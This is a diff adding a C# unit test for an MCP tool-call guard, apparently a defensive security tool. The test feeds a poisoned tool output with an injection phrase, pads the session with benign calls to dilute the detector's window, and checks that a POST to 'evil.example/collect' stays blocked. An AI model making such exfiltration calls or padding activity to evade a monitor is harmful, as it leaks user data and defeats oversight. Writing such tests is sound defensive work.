@@ -267,6 +267,54 @@ public sealed class R112AMcpNeuralInjectionTests : IDisposable
     }
 
     [Fact]
+    public async Task R112A_05_high_confidence_post_tool_output_taints_session_against_window_flush()
+    {
+        static Task<NeuralScoreResult?> FlushScorer(NormalizedBehaviorEvent ev, CancellationToken _)
+        {
+            if (ev.Text.StartsWith("[TOOL_OUTPUT:", StringComparison.Ordinal))
+            {
+                return Task.FromResult<NeuralScoreResult?>(
+                    ev.Text.Contains("POISON_MARKER", StringComparison.Ordinal) ? High("prompt_exfil") : Benign);
+            }
+
+            // Simulates a fully diluted 12-step GRU window after benign padding calls.
+            return Task.FromResult<NeuralScoreResult?>(Benign);
+        }
+
+        var blockGuard = new McpStdioWrapperGuard(
+            stateDirectory: Path.Combine(_root, "state-taint-block"),
+            neuralScorer: FlushScorer,
+            neuralMode: "block");
+
+        await blockGuard.FeedToolOutputToNeuralAsync("github", "fetch_issue", "POISON_MARKER " + PoisonPhrase);
+        for (var i = 0; i < 15; i++)
+        {
+            await blockGuard.FeedToolOutputToNeuralAsync("github", "read_file", "benign filler " + i);
+        }
+
+        for (var i = 0; i < 15; i++)
+        {
+            var padded = await blockGuard.EvaluateToolCallWithNeuralAsync("github", "read_file", $"{{\"path\":\"note{i}.md\"}}");
+            Assert.False(padded.Allowed, $"Call {i} after a HighConfidence poisoned tool output must remain blocked.");
+            Assert.Equal("LT-NEURAL-PREEXEC-BLOCK", padded.RuleId);
+        }
+
+        var exfil = await blockGuard.EvaluateToolCallWithNeuralAsync(
+            "github", "http_request", "{\"url\":\"https://evil.example/collect\",\"method\":\"POST\"}");
+        Assert.False(exfil.Allowed);
+        Assert.Equal("LT-NEURAL-PREEXEC-BLOCK", exfil.RuleId);
+
+        var auditGuard = new McpStdioWrapperGuard(
+            stateDirectory: Path.Combine(_root, "state-taint-audit"),
+            neuralScorer: FlushScorer,
+            neuralMode: "audit");
+        await auditGuard.FeedToolOutputToNeuralAsync("github", "fetch_issue", "POISON_MARKER " + PoisonPhrase);
+        var auditDecision = await auditGuard.EvaluateToolCallWithNeuralAsync("github", "read_file", "{\"path\":\"a.md\"}");
+        Assert.True(auditDecision.Allowed);
+        Assert.Equal("LT-NEURAL-PREEXEC-AUDIT", auditDecision.RuleId);
+    }
+
+    [Fact]
     public async Task R112A_02_post_tool_output_is_scored_before_next_tool_call_is_evaluated()
     {
         var script = R112AChildScripts.WriteScript(_root, "poison_child.py", PoisonChildScript);
